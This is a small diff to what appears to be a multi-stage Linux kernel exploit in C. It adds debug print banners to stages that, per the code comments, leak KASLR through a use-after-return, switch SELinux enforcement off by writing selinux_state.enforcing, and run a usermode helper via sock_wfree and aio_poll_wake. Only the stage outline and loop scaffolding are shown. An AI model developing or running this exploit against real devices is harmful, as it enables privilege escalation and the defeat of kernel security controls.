@@ -3912,6 +3912,7 @@ int main(int argc, char **argv)
 		       v_cpu, q_cpu);
 
 		/* ---- Stage A: KASLR leak + controlled page P ---- */
+		fprintf(stderr, "=== STAGEA (UAR leak) ===\n");
 		for (idx = 0; idx < FULL_LEAK_MAX_STAGES; idx++) {
 			struct full_leak_stage stage;
 			unsigned int rot = getenv("NO_ROT") ? 0U : (idx & 3U);
@@ -3978,6 +3979,7 @@ int main(int argc, char **argv)
 		}
 
 		/* ---- Stage B: selinux_state.enforcing 1 -> 0 ---- */
+		fprintf(stderr, "\n=== STAGEB (selinux) ===\n");
 		{
 			int reclaim_cpus[4] = { cpus[3], cpus[2], cpus[1], cpus[0] };
 			bool done_b = false;
@@ -4094,6 +4096,7 @@ stage_b_done:;
 		}
 
 		/* ---- Stage C: UMH via sock_wfree -> wakequeue -> aio_poll_wake ---- */
+		fprintf(stderr, "\n=== STAGEC (UMH) ===\n");
 		{
 			int reclaim_cpus[4] = { cpus[3], cpus[2], cpus[1], cpus[0] };
 			bool done_c = false;
